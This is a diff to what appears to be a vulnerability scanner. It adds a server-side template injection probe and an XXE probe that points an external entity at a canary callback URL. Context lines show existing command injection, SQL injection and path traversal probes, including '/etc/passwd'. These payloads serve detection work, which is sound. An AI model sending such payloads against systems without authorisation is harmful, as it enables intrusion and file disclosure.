@@ -144,6 +144,37 @@ def sql_injection_probes(_canary) -> list[Probe]:  # noqa: ANN001
     ]
 
 
+_SSTI_HINTS = (
+    "template", "text", "name", "content", "body", "message", "input", "subject",
+    "title", "greeting", "value", "q", "query", "prompt", "label", "format",
+)
+_XML_HINTS = (
+    "xml", "data", "body", "content", "document", "doc", "payload", "input",
+    "feed", "config", "svg", "markup",
+)
+
+
+def template_injection_probes(_canary) -> list[Probe]:  # noqa: ANN001
+    # 1337*1337 = 1787569 -- a distinctive product that will not occur by chance.
+    return [
+        Probe(
+            bug_class=BugClass.TEMPLATE_INJECTION,
+            payload="{{1337*1337}}",
+            marker="1787569",
+            field_hints=_SSTI_HINTS,
+        )
+    ]
+
+
+def xxe_probes(canary) -> list[Probe]:  # noqa: ANN001
+    token = canary.new_token()
+    url = canary.url_for(token)
+    payload = f'<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "{url}">]><r>&xxe;</r>'
+    return [
+        Probe(bug_class=BugClass.XXE, payload=payload, token=token, field_hints=_XML_HINTS)
+    ]
+
+
 def path_traversal_probes(_canary) -> list[Probe]:  # noqa: ANN001
     payloads = [
         "/etc/passwd",
@@ -165,4 +196,6 @@ def all_probe_generators():
         command_injection_probes,
         path_traversal_probes,
         sql_injection_probes,
+        template_injection_probes,
+        xxe_probes,
     ]
